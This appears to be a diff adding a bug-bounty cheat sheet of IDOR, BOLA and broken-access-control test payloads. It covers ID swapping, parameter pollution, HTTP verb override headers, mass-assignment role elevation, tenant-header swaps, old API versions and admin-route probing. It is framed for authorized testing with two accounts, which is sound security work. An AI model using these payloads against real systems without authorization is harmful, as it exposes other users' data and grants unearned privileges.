@@ -1,0 +1,69 @@
+# IDOR / BOLA / Broken Access Control — the #1 bug-bounty bug class
+# Access another user's/tenant's object, or an action above your privilege, by
+# manipulating identifiers and request shape. Authorized targets only.
+# (OWASP API Top 10: API1 BOLA, API5 BFLA. Needs 2 test accounts to prove cross-user.)
+
+# ── 1. Identifier manipulation ────────────────────────────────────────────────
+GET /api/user/1001        → 1002, 1000, 1, 0, -1, 99999
+/api/orders/ORD-1001      → ORD-1002        # sequential strings
+/invoice?id=1001          → 1002
+/download?file=report_1001.pdf → report_1002.pdf
+# Encoded / hashed IDs:
+#   base64:  MТAwMg==  (decode, ++, re-encode)
+#   md5/sha of a small int → precompute neighbors
+#   UUIDv1 (time-based) is guessable; UUIDv4 isn't — but check if it leaks elsewhere.
+
+# ── 2. Parameter pollution / add the missing owner param ──────────────────────
+/api/me                     → /api/me?user_id=1002
+/api/account                → /api/account?id=1002
+POST {"id":"self"}          → {"id":1002}
+?user_id=1001&user_id=1002   # HPP: server may trust the 2nd (or 1st)
+id=1001&id=1002
+
+# ── 3. HTTP method / verb tampering ───────────────────────────────────────────
+GET /api/user/1002          (read blocked) → try HEAD, or
+PUT/PATCH/DELETE /api/user/1002   # write endpoint less protected than read
+POST → PUT (update someone else's object)
+# Override headers:
+X-HTTP-Method-Override: PUT
+X-Method-Override: DELETE
+
+# ── 4. Wrapper / nesting / mass-assignment (see mass_assignment.txt) ──────────
+{"user":{"id":1002}}
+{"data":{"attributes":{"id":1002}}}
+{"id":1001,"role":"admin"}           # elevate while editing self
+
+# ── 5. Content-type / format swap ─────────────────────────────────────────────
+# .json vs no ext, add .xml / .csv, or Accept: application/xml — different handler,
+# weaker authz. Append /../ to escape a per-object check.
+
+# ── 6. BFLA — reach functions above your role ─────────────────────────────────
+# As a normal user, call admin-only routes directly (don't rely on the UI hiding them):
+/admin/users   /admin/export   /api/admin/*   /internal/*   /api/v1/admin/metrics
+# Function-level: can a "viewer" POST to an "editor" endpoint?
+
+# ── 7. Tenant / org isolation ─────────────────────────────────────────────────
+/org/ACME/...    → /org/OTHERCO/...
+X-Tenant-ID: 2   X-Org-Id: other   X-Account: 1002
+# JWT/claim says org=1 but the path says org=2 — which wins?
+
+# ── 8. Old API versions & GraphQL node() ──────────────────────────────────────
+/v2/users/1002  (403)  →  /v1/users/1002  (200)   # old version lacks the check
+# GraphQL: node(id:"...") / nested edges reach objects the top query guards (see graphql.txt)
+
+# ── 9. Predictable "secret" links ─────────────────────────────────────────────
+# Shared/invite/reset links with sequential or short tokens; files at guessable paths;
+# "unlisted" resources with enumerable IDs.
+
+# ── 10. Blind / second-order IDOR ─────────────────────────────────────────────
+# The object isn't returned, but your change affects victim 1002 (their email gets
+# updated, their notification fires). Confirm from the second account.
+
+# ── TOOLS ───────────────────────────────────────────────────────────────────
+# Burp: Autorize / AuthMatrix (replay every request as user B, flag 200s),
+#   Auth Analyzer, Param Miner. Arjun for hidden owner params.
+
+# ── CONFIRM ───────────────────────────────────────────────────────────────────
+# Use TWO accounts: perform the action as A against B's object and verify from B's
+# session that B's data was read/changed. Report the exact request + the cross-user
+# effect. A 200 on your own object isn't IDOR.
